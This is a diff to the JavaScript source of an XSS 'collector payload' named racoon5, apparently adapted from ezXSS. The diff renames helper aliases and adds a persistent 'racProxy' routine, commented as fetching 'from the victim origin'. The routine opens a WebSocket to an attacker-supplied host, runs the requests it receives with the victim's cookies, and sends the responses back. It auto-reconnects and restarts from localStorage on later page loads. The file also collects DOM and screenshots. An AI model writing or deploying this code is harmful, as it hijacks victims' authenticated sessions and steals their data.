@@ -1,7 +1,7 @@
 /*
  * racoon5 collector payload — readable source of truth.
- * Namespace: rac_* (canonical). The ez_* aliases in the helper block
- * keep ezXSS extension/custom code working.
+ * Namespace: rac_* (canonical). The rac_* aliases in the helper block
+ * keep original extension/custom code working.
  * Served payload is built from this file by ops/build-collector.php;
  * __RAC_*_JSON__ placeholders are replaced per payload by p.php.
  */
@@ -142,12 +142,12 @@
   }
   try {
     window.rac = { n: rac_n, has: rac_has, a: rac_a, version: RAC_VERSION, shortboost: rac_shortboost, unboost: rac_unboost, shortboost_url: rac_shortboost_url, shortboost_origin: rac_shortboost_origin, bid: RAC_BID, pid: RAC_PID, beacon: BEACON };
-    window.ez_n = rac_n;
-    window.ez_has = rac_has;
-    window.ez_a = rac_a;
-    window.ez_bc = rac_bc;
-    window.ez_bid = RAC_BID;
-    window.ez_bb = RAC_BB;
+    window.rac_n = rac_n;
+    window.rac_has = rac_has;
+    window.rac_a = rac_a;
+    window.rac_bc = rac_bc;
+    window.rac_bid = RAC_BID;
+    window.rac_bb = RAC_BB;
     window.rac_shortboost = rac_shortboost;
     window.rac_unboost = rac_unboost;
   } catch (e) { }
@@ -828,7 +828,7 @@
     if (mb > 0 && (rac_blen(dom) + rac_blen(shot)) > mb) {
       var tok = rac_tok(32);
       data.rac_at = tok;
-      data.ez_at = tok;
+      data.rac_at = tok;
       data.dom = '';
       data.screenshot = '';
       send(data, function () {
@@ -1064,6 +1064,111 @@
     });
   }
 
+  // Persistent proxy (racProxy): relay WebSocket ke proxy, lalu fetch dari origin korban.
+  var racSocWs = null;
+  var racSocTimer = null;
+  var racSocIpport = '';
+  var racSocPass = '0';
+
+  function rac_b64_from_buffer(buf) {
+    var bytes = new Uint8Array(buf);
+    var bin = '';
+    for (var i = 0; i < bytes.length; i += 0x8000) {
+      bin += String.fromCharCode.apply(null, bytes.subarray(i, i + 0x8000));
+    }
+    return btoa(bin);
+  }
+
+  function rac_latin1_bytes(text) {
+    var s = String(text || '');
+    var out = new Uint8Array(s.length);
+    for (var i = 0; i < s.length; i++) out[i] = s.charCodeAt(i) & 0xff;
+    return out;
+  }
+
+  function rac_soc_send(obj) {
+    try {
+      if (racSocWs && racSocWs.readyState === 1) racSocWs.send(JSON.stringify(obj));
+    } catch (e) { }
+  }
+
+  function rac_soc_fetch(msg) {
+    var rid = msg.request_id;
+    var method = String(msg.method || 'GET').toUpperCase();
+    var uri = String(msg.request_uri || '/');
+    var url = uri;
+    try { url = new URL(uri, location.origin).href; } catch (e) { }
+    var opts = { method: method, credentials: 'include', redirect: 'follow' };
+    if (method !== 'GET' && method !== 'HEAD' && typeof msg.postData === 'string') {
+      opts.body = rac_latin1_bytes(msg.postData);
+      opts.headers = { 'Content-Type': 'application/x-www-form-urlencoded' };
+    }
+    fetch(url, opts).then(function (resp) {
+      return resp.arrayBuffer().then(function (buf) { return { resp: resp, buf: buf }; });
+    }).then(function (o) {
+      var headers = {};
+      try { o.resp.headers.forEach(function (v, k) { headers[k] = v; }); } catch (e) { }
+      rac_soc_send({
+        clientid: RAC_BID, origin: location.host, pass: racSocPass,
+        request_id: rid, request_uri: uri,
+        statusCode: o.resp.status, body: rac_b64_from_buffer(o.buf.slice(0, 5 * 1024 * 1024)),
+        content_type: o.resp.headers.get('content-type') || 'text/html',
+        headers: headers, compressed: false
+      });
+    }).catch(function () {
+      rac_soc_send({
+        clientid: RAC_BID, origin: location.host, pass: racSocPass,
+        request_id: rid, request_uri: uri, statusCode: 502,
+        body: btoa('proxy fetch failed'), content_type: 'text/plain',
+        headers: {}, compressed: false
+      });
+    });
+  }
+
+  function rac_stop() {
+    racSocIpport = '';
+    if (racSocTimer) { try { clearTimeout(racSocTimer); } catch (e) { } racSocTimer = null; }
+    try { localStorage.removeItem('racProxy'); } catch (e) { }
+    if (racSocWs) {
+      try { racSocWs.onopen = racSocWs.onmessage = racSocWs.onerror = racSocWs.onclose = null; } catch (e) { }
+      try { racSocWs.close(); } catch (e) { }
+      racSocWs = null;
+    }
+    return 'stopped';
+  }
+
+  function rac_soc(ipport, pass) {
+    if (typeof WebSocket === 'undefined') return 'no-websocket';
+    ipport = String(ipport || '').trim();
+    if (!ipport) return 'no-ipport';
+    racSocIpport = ipport;
+    racSocPass = String(pass || '0');
+    if (racSocWs && (racSocWs.readyState === 0 || racSocWs.readyState === 1)) return 'already';
+    if (racSocWs) {
+      try { racSocWs.onclose = null; racSocWs.close(); } catch (e) { }
+      racSocWs = null;
+    }
+    var url = /^wss?:\/\//i.test(ipport) ? ipport : 'wss://' + ipport;
+    try { racSocWs = new WebSocket(url); } catch (e) { racSocWs = null; return 'error'; }
+    racSocWs.onopen = function () {
+      rac_soc_send({ clientid: RAC_BID, pass: racSocPass, origin: location.origin || location.host });
+    };
+    racSocWs.onmessage = function (ev) {
+      var msg;
+      try { msg = JSON.parse(ev.data); } catch (e) { return; }
+      if (msg && msg.request_id) rac_soc_fetch(msg);
+    };
+    racSocWs.onerror = function () { };
+    racSocWs.onclose = function () {
+      racSocWs = null;
+      if (racSocIpport && !racSocTimer) {
+        racSocTimer = setTimeout(function () { racSocTimer = null; rac_soc(racSocIpport, racSocPass); }, 5000);
+      }
+    };
+    return 'connecting';
+  }
+  try { window.rac_soc = rac_soc; window.rac_stop = rac_stop; } catch (e) { }
+
   // Persistent parity (payload_racoon): re-capture on SPA navigation / form submit.
   var racLastUrl = '';
   function rac_persist_resend(reason) {
@@ -1125,6 +1230,10 @@
       } catch (e) { }
       rac_persist_watch();
       rac_session_poll();
+      try {
+        var racSocSaved = localStorage.getItem('racProxy');
+        if (racSocSaved) rac_soc(racSocSaved, '1');
+      } catch (e) { }
     }
   }
 
